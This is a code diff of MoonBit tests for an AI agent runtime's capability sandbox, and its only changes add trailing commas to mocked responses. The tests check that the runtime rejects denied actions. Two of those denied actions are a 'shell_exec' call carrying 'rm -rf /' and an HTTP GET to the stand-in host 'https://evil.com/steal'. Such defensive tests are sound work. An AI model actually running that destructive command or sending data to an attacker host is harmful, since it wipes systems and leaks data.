@@ -45,7 +45,7 @@ test "Demo: rollback with irreversible effects" {
     "POST",
     "https://api.example.com/notify",
     Some(b"{\"message\": \"hello\"}"),
-    fn(_method, _url, _body) { { status: 200, body: b"ok" } },
+    fn(_method, _url, _body) { { status: 200, body: b"ok", } },
   )
   println("Side effect 3: HTTP POST -> status \{http_response.status}")
 
@@ -54,7 +54,7 @@ test "Demo: rollback with irreversible effects" {
     "slack_post",
     Some("{\"channel\": \"#general\", \"text\": \"Hello!\"}"),
     fn(_tool, _input) {
-      { success: true, output: Some("message sent"), error: None }
+      { success: true, output: Some("message sent"), error: None, }
     },
   )
   println("Side effect 4: MCP slack_post -> success=\{mcp_result.success}")
@@ -668,7 +668,7 @@ test "Demo: sandbox capability restrictions" {
   // MCP 呼び出しは拒否される（sandbox は MCP 許可なし）
   let mcp_result = try {
     let _ = rt.mcp_call("any_tool", None, fn(_, _) {
-      { success: true, output: None, error: None }
+      { success: true, output: None, error: None, }
     })
     Ok(())
   } catch {
@@ -697,14 +697,14 @@ test "Demo: agent mode with specific capabilities" {
   // 許可されたツール
   let mcp_input = "{\"path\": \"/data\"}"
   let result1 = rt.mcp_call("file_read", Some(mcp_input), fn(_, _) {
-    { success: true, output: Some("file content"), error: None }
+    { success: true, output: Some("file content"), error: None, }
   })
   println("file_read: success=" + result1.success.to_string())
 
   // 許可されていないツール
   let result2 = try {
     let _ = rt.mcp_call("shell_exec", Some("rm -rf /"), fn(_, _) {
-      { success: true, output: None, error: None }
+      { success: true, output: None, error: None, }
     })
     Ok(())
   } catch {
@@ -722,14 +722,14 @@ test "Demo: agent mode with specific capabilities" {
     _,
     _,
   ) {
-    { status: 200, body: b"[]" }
+    { status: 200, body: b"[]", }
   })
   println("api.openai.com: status=" + http1.status.to_string())
 
   // 許可されていないホストへの HTTP
   let http2 = try {
     let _ = rt.http_request("GET", "https://evil.com/steal", None, fn(_, _, _) {
-      { status: 200, body: b"" }
+      { status: 200, body: b"", }
     })
     Ok(())
   } catch {
